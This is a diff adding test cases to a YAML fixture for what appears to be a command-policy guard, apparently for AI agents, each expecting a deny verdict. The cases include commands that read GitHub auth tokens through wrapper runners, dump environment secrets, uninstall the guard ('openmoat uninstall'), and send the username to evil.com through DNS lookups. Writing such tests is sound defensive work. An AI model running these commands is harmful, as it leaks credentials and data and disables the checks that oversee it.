@@ -8524,3 +8524,44 @@
   threat: T1
   action: { shell: "lpass show --password github" }
   expect: { verdict: deny, rules: [secrets-paths] }
+# Runners that hand the rest of their line to another program.
+- id: T1-poetry-run-token
+  threat: T1
+  action: { shell: "poetry run gh auth token" }
+  expect: { verdict: deny, rules: [secrets-paths] }
+- id: T1-bundle-exec-token
+  threat: T1
+  action: { shell: "bundle exec gh auth token" }
+  expect: { verdict: deny, rules: [secrets-paths] }
+- id: T1-mise-exec-token
+  threat: T1
+  action: { shell: "mise exec -- gh auth token" }
+  expect: { verdict: deny, rules: [secrets-paths] }
+- id: T1-op-run-env
+  threat: T1
+  action: { shell: "op run --env-file=x.env -- printenv" }
+  expect: { verdict: deny, rules: [env-dump] }
+- id: T1-xcrun-token
+  threat: T1
+  action: { shell: "xcrun gh auth token" }
+  expect: { verdict: deny, rules: [secrets-paths] }
+- id: T1-cross-env-token
+  threat: T1
+  action: { shell: "cross-env A=1 gh auth token" }
+  expect: { verdict: deny, rules: [secrets-paths] }
+- id: T1-gtimeout-token
+  threat: T1
+  action: { shell: "gtimeout 5 gh auth token" }
+  expect: { verdict: deny, rules: [secrets-paths] }
+- id: T9-gfind-exec-uninstall
+  threat: T9
+  action: { shell: "gfind . -maxdepth 0 -exec openmoat uninstall \\;" }
+  expect: { verdict: deny, rules: [kernel-self] }
+- id: T1-ping6-built-name
+  threat: T1
+  action: { shell: "ping6 $(whoami).evil.com" }
+  expect: { verdict: deny, rules: [default.net] }
+- id: T1-dscacheutil-built-name
+  threat: T1
+  action: { shell: "dscacheutil -q host -a name $(whoami).evil.com" }
+  expect: { verdict: deny, rules: [default.net] }
